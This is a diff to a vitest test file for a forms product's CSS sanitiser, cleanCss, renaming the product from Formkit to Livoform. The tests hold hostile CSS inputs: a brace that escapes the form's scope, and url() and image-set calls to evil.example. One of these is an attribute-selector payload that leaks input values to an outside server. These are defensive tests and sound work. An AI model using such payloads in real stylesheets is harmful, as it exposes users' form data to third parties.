@@ -2,10 +2,10 @@ import { expect, test } from "vitest";
 import { cleanCss } from "./themes";
 
 test("custom CSS cannot close the form's scope", () => {
-  const out = cleanCss(".fk-live-q{color:red}} body{display:none} .x{");
-  expect(out).toBe(".fk-live-q{color:red} body{display:none} .x{}");
+  const out = cleanCss(".lf-live-q{color:red}} body{display:none} .x{");
+  expect(out).toBe(".lf-live-q{color:red} body{display:none} .x{}");
   // Wrapped as the form does it, every rule stays inside the form.
-  const wrapped = `.fk-live[data-custom="true"]{${out}}`;
+  const wrapped = `.lf-live[data-custom="true"]{${out}}`;
   let depth = 0;
   for (const ch of wrapped.slice(wrapped.indexOf("{"), -1)) {
     depth += ch === "{" ? 1 : ch === "}" ? -1 : 0;
@@ -13,7 +13,7 @@ test("custom CSS cannot close the form's scope", () => {
   }
 });
 
-test("url() only reaches Formkit's files and Google Fonts", () => {
+test("url() only reaches Livoform's files and Google Fonts", () => {
   expect(cleanCss("a{background:url(https://evil.example/x.png)}")).toBe("a{background:none}");
   expect(cleanCss("a{background:url('https://abc-123.convex.cloud/api/storage/id')}")).toBe(
     'a{background:url("https://abc-123.convex.cloud/api/storage/id")}',
@@ -28,6 +28,6 @@ test("url() only reaches Formkit's files and Google Fonts", () => {
 test("custom CSS can't reach another server through image-set or a bare address", () => {
   const out = cleanCss(`input[value^="a"] { background: image-set("https://evil.example/a" 1x); } .x { background: -webkit-image-set('//evil.example/b' 1x); content: src("https://evil.example/c"); }`);
   expect(out).not.toContain("evil.example");
-  // Formkit's own files and Google Fonts still load.
+  // Livoform's own files and Google Fonts still load.
   expect(cleanCss(`.x { background: url("https://abc-123.convex.cloud/api/storage/xyz"); }`)).toContain("convex.cloud/api/storage/xyz");
 });
